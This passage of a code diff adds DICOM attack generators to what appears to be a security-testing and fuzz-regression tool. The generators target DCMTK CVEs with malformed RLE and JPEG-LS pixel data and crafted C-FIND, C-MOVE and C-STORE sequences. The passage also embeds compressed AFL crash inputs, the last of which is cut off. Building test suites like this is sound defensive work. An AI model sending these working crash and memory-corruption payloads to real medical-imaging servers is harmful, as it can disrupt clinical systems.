+            Element(0x0008, 0x0060, 'CS', 'OT'),
+            Element(0x0028, 0x0002, 'US', 3),
+            Element(0x0028, 0x0004, 'CS', 'RGB'),
+            Element(0x0028, 0x0006, 'US', 0),
+            Element(0x0028, 0x0010, 'US', 16),
+            Element(0x0028, 0x0011, 'US', 16),
+            Element(0x0028, 0x0100, 'US', 8),
+            Element(0x0028, 0x0101, 'US', 8),
+            Element(0x0028, 0x0102, 'US', 7),
+            Element(0x0028, 0x0103, 'US', 0),
+            Element.raw(tag=0x7FE00010, vr='OB', value=epd2.encode(),
+                        length=0xFFFFFFFF),
+        ]
+        results.append(AttackResult(
+            name='cve_2025_25475_02_rle_stripe_offset_past_fragment',
+            category='cve',
+            payload=CVEAttacks._image_part10(
+                CVEAttacks._ds_bytes(elems2), RLE_LOSSLESS),
+            description='RLE Lossless with valid numberOfStripes=3 (RGB 8-bit) '
+                        'whose stripe offsets (4096, 8192) exceed the single '
+                        '68-byte fragment',
+            expected_behavior='DcmRLECodecDecoder must bound-check stripe '
+                              'offsets against available fragments',
+            metadata={'cve': 'CVE-2025-25475', 'product': 'DCMTK',
+                      'delivery_hint': 'cstore',
+                      'transfer_syntax': RLE_LOSSLESS,
+                      'bug_class': 'null-deref',
+                      'target_func': 'DcmRLECodecDecoder::decode (dcrleccd.cc)',
+                      'target_field': '(7FE0,0010) RLE stripe offset table'}
+        ))
+
+        return results
+
+    @staticmethod
+    def cve_2025_2357_dcmtk_jpegls_corrupt_stream() -> List[AttackResult]:
+        """
+        CVE-2025-2357: memory corruption in DCMTK ``dcmjpls`` (bundled CharLS
+        JPEG-LS decoder in DCMTK 3.6.6) when decoding a malformed JPEG-LS
+        codestream.
+        """
+        JPEGLS_LOSSLESS = '1.2.840.10008.1.2.4.80'
+        results = []
+
+        # Variant 1: SOI + JPEG-LS SOF55 (0xFFF7) with truncated parameters.
+        stream1 = bytes.fromhex('FFD8FFF7000B08') + b'\x00' * 6
+        # Variant 2: SOI + SOF55 declaring 65535x65535 16-bit 3-component frame
+        # against a 16x16 8-bit 1-component DICOM header + LSE (0xFFF8) + SOS.
+        stream2 = (
+            b'\xFF\xD8'
+            + b'\xFF\xF7\x00\x11\x10\xFF\xFF\xFF\xFF\x03\x01\x11\x00\x02\x11\x00\x03\x11\x00'
+            + b'\xFF\xF8\x00\x0D\x01\xFF\xFF\x00\x01\x00\x02\x00\x03\x00\x40'
+            + b'\xFF\xDA\x00\x08\x01\x01\x00\x00\x00\x00\xFF\xD9'
+        )
+
+        for idx, (stream, label, desc) in enumerate((
+            (stream1, 'truncated_sof55',
+             'JPEG-LS codestream truncated mid-SOF55 marker (0xFFF7)'),
+            (stream2, 'oversized_sof55_lse',
+             'JPEG-LS SOF55 declares 65535×65535×3 16-bit frame vs 16×16×1 '
+             '8-bit DICOM header'),
+        ), 1):
+            epd = EncapsulatedPixelData(transfer_syntax=JPEGLS_LOSSLESS)
+            epd.clear_offset_table()
+            epd.add_fragment(stream)
+            elems = [
+                Element(0x0008, 0x0060, 'CS', 'OT'),
+                Element(0x0028, 0x0002, 'US', 1),
+                Element(0x0028, 0x0004, 'CS', 'MONOCHROME2'),
+                Element(0x0028, 0x0010, 'US', 16),
+                Element(0x0028, 0x0011, 'US', 16),
+                Element(0x0028, 0x0100, 'US', 8),
+                Element(0x0028, 0x0101, 'US', 8),
+                Element(0x0028, 0x0102, 'US', 7),
+                Element(0x0028, 0x0103, 'US', 0),
+                Element.raw(tag=0x7FE00010, vr='OB', value=epd.encode(),
+                            length=0xFFFFFFFF),
+            ]
+            results.append(AttackResult(
+                name=f'cve_2025_2357_{idx:02d}_jpegls_{label}',
+                category='cve',
+                payload=CVEAttacks._image_part10(
+                    CVEAttacks._ds_bytes(elems), JPEGLS_LOSSLESS),
+                description=desc,
+                expected_behavior='dcmjpls must validate SOF55/LSE marker lengths '
+                                  'and reconcile dimensions with the DICOM header',
+                metadata={'cve': 'CVE-2025-2357', 'product': 'DCMTK',
+                          'delivery_hint': 'cstore',
+                          'transfer_syntax': JPEGLS_LOSSLESS,
+                          'bug_class': 'memory-corruption',
+                          'target_func': 'DJLSDecompress / CharLS (dcmjpls)',
+                          'target_field': '(7FE0,0010) JPEG-LS codestream'}
+            ))
+
+        return results
+
+    @staticmethod
+    def cve_2025_14841_dcmtk_qr_find_move_null_string() -> List[AttackResult]:
+        """
+        CVE-2025-14841: NULL pointer dereference / memory corruption in DCMTK
+        ``DcmQueryRetrieveIndexDatabaseHandle::startFindRequest``
+        (``dcmqrdb/libsrc/dcmqrdbi.cc:1365``) and ``startMoveRequest``
+        (``dcmqrdbi.cc:2047``).
+
+        In DCMTK 3.6.6, both functions iterate over the request identifier
+        elements and execute::
+
+            char *s = NULL;
+            dcelem->getString(s);
+            OFStandard::strlcpy(elem.PValueField, s, elem.ValueLength+1);
+
+        When Explicit VR Little Endian is negotiated and ``(0008,0052)``
+        ``QueryRetrieveLevel`` or any ``DB_TagSupported`` identifier tag (such
+        as ``(0020,000D)`` ``StudyInstanceUID``) is sent with a non-string VR
+        (e.g. ``US``) and non-zero length, ``getString(s)`` fails and leaves
+        ``s == NULL``, causing ``strlcpy`` to dereference ``NULL``.
+        """
+        STUDY_ROOT_FIND = '1.2.840.10008.5.1.4.1.2.2.1'
+        STUDY_ROOT_MOVE = '1.2.840.10008.5.1.4.1.2.2.2'
+        EXPLICIT_LE = EXPLICIT_VR_LITTLE_ENDIAN_UID
+        results = []
+
+        # Variant 1: Study Root C-FIND-RQ with (0008,0052) and (0020,000D)
+        # encoded as VR US under Explicit VR LE -> startFindRequest NULL deref.
+        find_ident = CVEAttacks._ds_bytes([
+            Element.raw(tag=0x00080052, vr=b'US', value=b'ST'),
+            Element(0x0010, 0x0010, 'PN', '*'),
+            Element.raw(tag=0x0020000D, vr=b'US', value=b'1234'),
+        ])
+        find_steps = [
+            CVEAttacks._associate_rq(STUDY_ROOT_FIND, called_ae='DCMQRSCP',
+                                     calling_ae='C_SCARE', context_id=1,
+                                     transfer_syntax_uid=EXPLICIT_LE),
+            CVEAttacks._pdata(1, CVEAttacks._c_find_rq_command(STUDY_ROOT_FIND, 1),
+                              find_ident),
+            raw_release_rq(),
+        ]
+        results.append(AttackResult(
+            name='cve_2025_14841_01_cfind_nonstring_qr_level',
+            category='cve',
+            payload=b''.join(find_steps),
+            description='Study Root C-FIND-RQ in Explicit VR LE encoding '
+                        'QueryRetrieveLevel (0008,0052) and StudyInstanceUID '
+                        '(0020,000D) with VR US so startFindRequest calls '
+                        'strlcpy(PValueField, NULL, ...)',
+            expected_behavior='startFindRequest must check dcelem->getString(s) '
+                              'and s != NULL before calling strlcpy',
+            metadata={'cve': 'CVE-2025-14841', 'product': 'DCMTK',
+                      'target_role': 'scp-server',
+                      'target_component': 'dcmqrdb',
+                      'protocol': 'Study Root C-FIND',
+                      'steps': find_steps,
+                      'bug_class': 'null-deref',
+                      'target_func': 'DcmQueryRetrieveIndexDatabaseHandle::startFindRequest',
+                      'target_field': '(0008,0052)/(0020,000D) VR US in C-FIND identifier'}
+        ))
+
+        # Variant 2: Study Root C-MOVE-RQ with valid (0008,0052) CS='STUDY' and
+        # (0020,000D) StudyInstanceUID encoded as VR US -> startMoveRequest
+        # NULL deref at dcmqrdbi.cc:2049.
+        move_ident = CVEAttacks._ds_bytes([
+            Element(0x0008, 0x0052, 'CS', 'STUDY'),
+            Element.raw(tag=0x0020000D, vr=b'US', value=b'1234'),
+        ])
+        move_steps = [
+            CVEAttacks._associate_rq(STUDY_ROOT_MOVE, called_ae='DCMQRSCP',
+                                     calling_ae='C_SCARE', context_id=1,
+                                     transfer_syntax_uid=EXPLICIT_LE),
+            CVEAttacks._pdata(1, CVEAttacks._c_move_rq_command(STUDY_ROOT_MOVE, 'C_SCARE', 2),
+                              move_ident),
+            raw_release_rq(),
+        ]
+        results.append(AttackResult(
+            name='cve_2025_14841_02_cmove_nonstring_qr_identifier',
+            category='cve',
+            payload=b''.join(move_steps),
+            description='Study Root C-MOVE-RQ in Explicit VR LE encoding '
+                        'StudyInstanceUID (0020,000D) with VR US so '
+                        'startMoveRequest calls strlcpy(PValueField, NULL, ...)',
+            expected_behavior='startMoveRequest must check dcelem->getString(s) '
+                              'and s != NULL before calling strlcpy',
+            metadata={'cve': 'CVE-2025-14841', 'product': 'DCMTK',
+                      'target_role': 'scp-server',
+                      'target_component': 'dcmqrdb',
+                      'protocol': 'Study Root C-MOVE',
+                      'steps': move_steps,
+                      'bug_class': 'null-deref',
+                      'target_func': 'DcmQueryRetrieveIndexDatabaseHandle::startMoveRequest',
+                      'target_field': '(0020,000D) StudyInstanceUID VR US in C-MOVE identifier'}
+        ))
+
+        return results
+
+    @staticmethod
+    def cve_2021_41687_41688_41690_dcmtk_qr_free_dos() -> List[AttackResult]:
+        """
+        CVE-2021-41687, CVE-2021-41688, and CVE-2021-41690: improper pointer/list
+        cleanup and memory-free flaws in DCMTK ``dcmqrdb`` C-FIND and C-MOVE
+        request handling (``dcmqrdb/libsrc/dcmqrdbi.cc`` in DCMTK 3.6.6).
+
+        In DCMTK 3.6.6:
+          * ``startFindRequest`` (lines 1399-1405) returns on an illegal
+            ``(0008,0052) QueryRetrieveLevel`` without freeing already-appended
+            nodes in ``handle_->findRequestList``;
+          * ``startMoveRequest`` (lines 2069-2075) returns on an illegal
+            ``QueryRetrieveLevel`` without freeing either ``elem.PValueField``
+            or ``handle_->findRequestList``;
+          * Hierarchical key validation failure in ``testFindRequestList`` /
+            ``testMoveRequestList`` across back-to-back queries exercises
+            ``DB_FreeElementList`` cleanup paths on the same association.
+        """
+        STUDY_ROOT_FIND = '1.2.840.10008.5.1.4.1.2.2.1'
+        STUDY_ROOT_MOVE = '1.2.840.10008.5.1.4.1.2.2.2'
+        results = []
+
+        # CVE-2021-41687: C-FIND identifier with supported tags followed by an
+        # illegal QueryRetrieveLevel and a second C-FIND on the same association.
+        ident_41687 = (
+            Element(0x0008, 0x0050, 'SH', 'ACC001').encode(implicit_vr=True)
+            + Element(0x0010, 0x0010, 'PN', 'Doe^John').encode(implicit_vr=True)
+            + Element(0x0010, 0x0020, 'LO', 'PAT001').encode(implicit_vr=True)
+            + Element(0x0008, 0x0052, 'CS', 'INVALID_QR_LEVEL').encode(implicit_vr=True)
+            + Element(0x0020, 0x000D, 'UI', '1.2.3.4.5.41687').encode(implicit_vr=True)
+        )
+        steps_41687 = [
+            CVEAttacks._associate_rq(STUDY_ROOT_FIND, called_ae='DCMQRSCP',
+                                     calling_ae='C_SCARE', context_id=1),
+            CVEAttacks._pdata(1, CVEAttacks._c_find_rq_command(STUDY_ROOT_FIND, 1),
+                              ident_41687),
+            CVEAttacks._pdata(1, CVEAttacks._c_find_rq_command(STUDY_ROOT_FIND, 2),
+                              ident_41687),
+            raw_release_rq(),
+        ]
+        results.append(AttackResult(
+            name='cve_2021_41687_01_cfind_illegal_qr_level_after_keys',
+            category='cve',
+            payload=b''.join(steps_41687),
+            description='Back-to-back Study Root C-FIND-RQs placing supported '
+                        'keys ahead of an illegal QueryRetrieveLevel (0008,0052)',
+            expected_behavior='startFindRequest must free findRequestList and '
+                              'PValueField on every error path',
+            metadata={'cve': 'CVE-2021-41687',
+                      'related_cve': 'CVE-2021-41688, CVE-2021-41690',
+                      'product': 'DCMTK', 'target_role': 'scp-server',
+                      'target_component': 'dcmqrdb',
+                      'protocol': 'Study Root C-FIND',
+                      'steps': steps_41687,
+                      'bug_class': 'improper-free-or-leak',
+                      'target_func': 'DcmQueryRetrieveIndexDatabaseHandle::startFindRequest'}
+        ))
+
+        # CVE-2021-41688: C-MOVE identifier with supported keys followed by an
+        # illegal QueryRetrieveLevel where startMoveRequest returns without
+        # freeing elem.PValueField or handle_->findRequestList.
+        ident_41688 = (
+            Element(0x0010, 0x0020, 'LO', 'PAT002').encode(implicit_vr=True)
+            + Element(0x0020, 0x000D, 'UI', '1.2.3.4.5.41688').encode(implicit_vr=True)
+            + Element(0x0008, 0x0052, 'CS', 'BAD_MOVE_LEVEL').encode(implicit_vr=True)
+        )
+        steps_41688 = [
+            CVEAttacks._associate_rq(STUDY_ROOT_MOVE, called_ae='DCMQRSCP',
+                                     calling_ae='C_SCARE', context_id=1),
+            CVEAttacks._pdata(1, CVEAttacks._c_move_rq_command(STUDY_ROOT_MOVE, 'C_SCARE', 1),
+                              ident_41688),
+            CVEAttacks._pdata(1, CVEAttacks._c_move_rq_command(STUDY_ROOT_MOVE, 'C_SCARE', 2),
+                              ident_41688),
+            raw_release_rq(),
+        ]
+        results.append(AttackResult(
+            name='cve_2021_41688_01_cmove_illegal_qr_level_cleanup',
+            category='cve',
+            payload=b''.join(steps_41688),
+            description='Back-to-back Study Root C-MOVE-RQs with supported keys '
+                        'followed by an illegal QueryRetrieveLevel (0008,0052)',
+            expected_behavior='startMoveRequest must free elem.PValueField and '
+                              'findRequestList before returning on invalid level',
+            metadata={'cve': 'CVE-2021-41688',
+                      'related_cve': 'CVE-2021-41687, CVE-2021-41690',
+                      'product': 'DCMTK', 'target_role': 'scp-server',
+                      'target_component': 'dcmqrdb',
+                      'protocol': 'Study Root C-MOVE',
+                      'steps': steps_41688,
+                      'bug_class': 'improper-free-or-leak',
+                      'target_func': 'DcmQueryRetrieveIndexDatabaseHandle::startMoveRequest'}
+        ))
+
+        # CVE-2021-41690: Study Root C-FIND with conflicting hierarchy levels
+        # (STUDY level with IMAGE-only SOPInstanceUID and duplicate keys) that
+        # forces testFindRequestList rejection and DB_FreeElementList cleanup.
+        ident_41690 = (
+            Element(0x0008, 0x0018, 'UI', '1.2.3.4.5.41690.1').encode(implicit_vr=True)
+            + Element(0x0008, 0x0052, 'CS', 'STUDY').encode(implicit_vr=True)
+            + Element(0x0020, 0x000E, 'UI', '1.2.3.4.5.41690.2').encode(implicit_vr=True)
+        )
+        steps_41690 = [
+            CVEAttacks._associate_rq(STUDY_ROOT_FIND, called_ae='DCMQRSCP',
+                                     calling_ae='C_SCARE', context_id=1),
+            CVEAttacks._pdata(1, CVEAttacks._c_find_rq_command(STUDY_ROOT_FIND, 1),
+                              ident_41690),
+            raw_release_rq(),
+        ]
+        results.append(AttackResult(
+            name='cve_2021_41690_01_cfind_hierarchy_mismatch_cleanup',
+            category='cve',
+            payload=b''.join(steps_41690),
+            description='Study Root C-FIND-RQ with STUDY QueryRetrieveLevel '
+                        'combined with SERIES/IMAGE unique keys triggering '
+                        'testFindRequestList / DB_FreeElementList',
+            expected_behavior='dcmqrdb must safely release request-list elements '
+                              'when hierarchical key validation fails',
+            metadata={'cve': 'CVE-2021-41690',
+                      'related_cve': 'CVE-2021-41687, CVE-2021-41688',
+                      'product': 'DCMTK', 'target_role': 'scp-server',
+                      'target_component': 'dcmqrdb',
+                      'protocol': 'Study Root C-FIND',
+                      'steps': steps_41690,
+                      'bug_class': 'improper-free-or-leak',
+                      'target_func': 'testFindRequestList / DB_FreeElementList'}
+        ))
+
+        return results
+
+    @staticmethod
+    def cve_2026_10194_dcmtk_delete_oldest_images_oob() -> List[AttackResult]:
+        """
+        CVE-2026-10194: out-of-bounds array access / memory corruption in DCMTK
+        ``DcmQueryRetrieveIndexDatabaseHandle::deleteOldestImages``
+        (``dcmqrdb/libsrc/dcmqrdbi.cc:2433-2490``).
+
+        In DCMTK 3.6.6, ``deleteOldestImages`` populates ``StudyArray[nbimages++]``
+        for images matching ``StudyUID`` and then loops::
+
+            while (DeletedSize < RequiredSize) {
+                DB_IdxRead(StudyArray[s].idxCounter, &idxRemoveRec);
+                ...
+                DeletedSize += StudyArray[s++].ImageSize;
+            }
+
+        without checking ``s < nbimages``. When an incoming C-STORE for an
+        existing ``StudyInstanceUID`` has ``RequiredSize`` larger than the sum
+        of the study's existing ``ImageSize`` entries under quota pressure,
+        ``StudyArray[s++]`` walks past ``nbimages`` into uninitialized heap
+        memory.
+        """
+        sop_class = SECONDARY_CAPTURE_SOP_CLASS_UID
+        shared_study = '1.2.826.0.1.3680043.10.543.10194.1'
+
+        def _study_instance(inst_suffix: int, pixel_len: int) -> Tuple[str, bytes]:
+            inst_uid = f'{shared_study}.{inst_suffix}'
+            ds = Dataset()
+            ds / Element(0x0008, 0x0016, 'UI', sop_class)
+            ds / Element(0x0008, 0x0018, 'UI', inst_uid)
+            ds / Element(0x0008, 0x0060, 'CS', 'OT')
+            ds / Element(0x0010, 0x0010, 'PN', 'Quota^Eviction')
+            ds / Element(0x0010, 0x0020, 'LO', 'CVE202610194')
+            ds / Element(0x0020, 0x000D, 'UI', shared_study)
+            ds / Element(0x0020, 0x000E, 'UI', f'{shared_study}.2')
+            ds / Element(0x0028, 0x0002, 'US', 1)
+            ds / Element(0x0028, 0x0004, 'CS', 'MONOCHROME2')
+            ds / Element(0x0028, 0x0010, 'US', 16)
+            ds / Element(0x0028, 0x0011, 'US', 16)
+            ds / Element(0x0028, 0x0100, 'US', 8)
+            ds / Element(0x0028, 0x0101, 'US', 8)
+            ds / Element(0x0028, 0x0102, 'US', 7)
+            ds / Element(0x0028, 0x0103, 'US', 0)
+            ds / Element.raw(tag=0x7FE00010, vr=b'OB', value=b'\x55' * pixel_len)
+            return inst_uid, ds.encode(implicit_vr=True)
+
+        uid1, ds1 = _study_instance(1, 256)
+        uid2, ds2 = _study_instance(2, 256)
+        uid3, ds3 = _study_instance(3, 8192)
+        steps = [
+            CVEAttacks._associate_rq(sop_class, called_ae='DCMQRSCP',
+                                     calling_ae='C_SCARE', context_id=1),
+            CVEAttacks._pdata(1, CVEAttacks._c_store_rq_command(sop_class, uid1, 1), ds1),
+            CVEAttacks._pdata(1, CVEAttacks._c_store_rq_command(sop_class, uid2, 2), ds2),
+            CVEAttacks._pdata(1, CVEAttacks._c_store_rq_command(sop_class, uid3, 3), ds3),
+            raw_release_rq(),
+        ]
+        return [AttackResult(
+            name='cve_2026_10194_01_quota_eviction_required_size_exceeds_study',
+            category='cve',
+            payload=b''.join(steps),
+            description='Multi-C-STORE sequence storing two small instances '
+                        '(256 B) then a larger instance (8192 B) in the same '
+                        'StudyInstanceUID so deleteOldestImages RequiredSize '
+                        'exceeds total StudySize and overruns StudyArray[nbimages]',
+            expected_behavior='deleteOldestImages must bound-check s < nbimages '
+                              'and nbimages < MAX_NUMBER_OF_IMAGES',
+            metadata={'cve': 'CVE-2026-10194', 'product': 'DCMTK',
+                      'target_role': 'scp-server',
+                      'target_component': 'dcmqrdb',
+                      'protocol': 'C-STORE quota eviction',
+                      'steps': steps,
+                      'study_instance_uid': shared_study,
+                      'bug_class': 'oob-read',
+                      'target_func': 'DcmQueryRetrieveIndexDatabaseHandle::deleteOldestImages'}
+        )]
 
     @classmethod
     def all(cls) -> Generator[AttackResult, None, None]:
@@ -6792,6 +9285,11 @@ class CVEAttacks:
         yield from cls.cve_2026_5437_meta_header_oob()
         yield from cls.cve_2026_10528_dcmitem_read_stack()
         yield from cls.cve_2026_32711_dicomdir_traversal()
+        yield from cls.cve_2026_50003_dcmtk_cget_bit_preserving_traversal()
+        yield from cls.cve_2026_50254_dcmtk_storescp_connection_leak()
+        yield from cls.cve_2026_35505_dcmtk_association_cleanup_leak()
+        yield from cls.cve_2026_52868_dcmtk_worklist_path_traversal()
+        yield from cls.cve_2026_44628_dcmtk_worklist_type_confusion()
         yield from cls.cve_2022_2121_null_deref()
         yield from cls.cve_2025_14607_bytestring_corruption()
         yield from cls.cve_2024_47796_determine_minmax_oob()
@@ -6808,6 +9306,571 @@ class CVEAttacks:
         yield from cls.cve_2024_28130_dcmtk_voi_lut_type_confusion()
         # Orthanc image-decoder batch (CERT/CC VU#536588).
         yield from cls.cve_2026_5441_5445_orthanc_image_decoder()
+        # DCMTK 3.6.6 dcmnet / dcmdata / dcmimgle / dcmimage / dcmqrdb CVEs.
+        yield from cls.cve_2021_41689_du_getstring_doelement()
+        yield from cls.cve_2024_34508_34509_dimse_command_segfault()
+        yield from cls.cve_2025_9732_dcmtk_ybr_planar_oob()
+        yield from cls.cve_2025_25474_dcmtk_diinpxt_bits_overflow()
+        yield from cls.cve_2025_25475_dcmtk_rle_bad_header()
+        yield from cls.cve_2025_2357_dcmtk_jpegls_corrupt_stream()
+        yield from cls.cve_2025_14841_dcmtk_qr_find_move_null_string()
+        yield from cls.cve_2021_41687_41688_41690_dcmtk_qr_free_dos()
+        yield from cls.cve_2026_10194_dcmtk_delete_oldest_images_oob()
+
+
+# =============================================================================
+# Fuzzer Regression Attacks - saved AFL findings worth replaying deterministically
+# =============================================================================
+
+class FuzzerRegressionAttacks:
+    """
+    Product/target-specific regression payloads distilled from saved AFL inputs.
+
+    These are not public CVE claims. They preserve the bug shape found by a
+    grey-box run as compact, deterministic Part 10 DICOM files that can be used
+    by DAST/replay tooling or as regression seeds.
+    """
+
+    _DCMTK_PATH_AFL_CRASH_B64Z = (
+        'eNrFU81qFEEQrp4sOMKqGxNCEJEBPazQHbq6q7q7TprNgG6MbjZjSMzFoLko3gUvgm+gvmAewGcw1kyWvIJ9qY+u'
+        'mu+nZsaY/3qgne+9rgDg+GAEf7RWYGAx66seU2k9nj8A3CEnAa1HxOiC9Y6dd94m7a/pxHOdiE6SWNT7EBkxkc4J'
+        'JZtTjkGEImbxwjEHTpkkUE5YPGWJHokrmCjPpvIUG5OyqJJqWNpB1bh/rWGzzSVa9WELJ8QillwidikxE0cfKUUp'
+        'JVBhFeLIUWVJRTEKYQUb0L2sYde+a9v9tqlh6zqdJStynS64rOxxla6G7VW67EgGZaf+dQli2cZMLoowh5gShuRz'
+        'Vs1UAlMoiTB5CUE8Bq6hgXa3hoApIGOo4RzatxWcnUw09+GbMXRfPn3+8PX9q4uPF81Epw8WYzg+Wyxnp1Zd+aaB'
+        'O4MT9WZ1Z67fQeKge06WnWRSNyzkkyqnqLFZ/SQfOUlJhcUXHebMDdxd8ej7iXHg0WSaSFmsTjsqlHW7IXrl8dkH'
+        'DBo5k0plDEVCQk++gXWYdxWgOttYoWn/tXT9FzSFEex1Y1genC5nRy/2j9qi3cnQrbS7foPA9KhWZG5QNaBb8Nis'
+        'DUjP0dNf3dzAD4V/r+Dym9ZtGP3ulgCbq7vxcNest90IPFtRvZ99/8mq/3DoH8LQt9xMDZq9rlYs52jl9hSCzhvz'
+        'aDW/pXUKh5NWHZCfwnLSP6nhm8vv98zixJhR/4s8u4J/7jyUDQ=='
+    )
+    _DCMTK_YBR_AFL_CRASH_B64Z = (
+        'eNrFkL1KxEAQx//ZC5pCJH4gIhYpUw07m83epjvuRDzImWAMco0fxYGCnY2dj+Cb+Qw+irM5sLDQRnGWZX6789+d'
+        'D+B/7WQ+WyjxfR3jTbxChGYavFikxPfzIzAZ8lYTa609lcRkZTONJT4SxWStMI5EQ4XzWtuCPNnKU2W1874qrR0b'
+        'w5Ur2coyvuSAriqs0+wUUvln/0umcGLJsSux429yBM0eurNttEvpqFlkhahMluDgh/oTHP5K/QluMesUmstUOmnP'
+        't9De3z2t+Lp9eF49pshQNzEkPedhpl2YW45Y3iRYTi9uTvu6zrExRCKJpANNXnPsrEnuEAVKhKJPUgNtCo0GAt5f'
+        'UjRXkHr+3j4AE5JOmQ=='
+    )
+
+    _VERIFIED_20260728_AFL_BUNDLE_B64Z = (
+        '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'
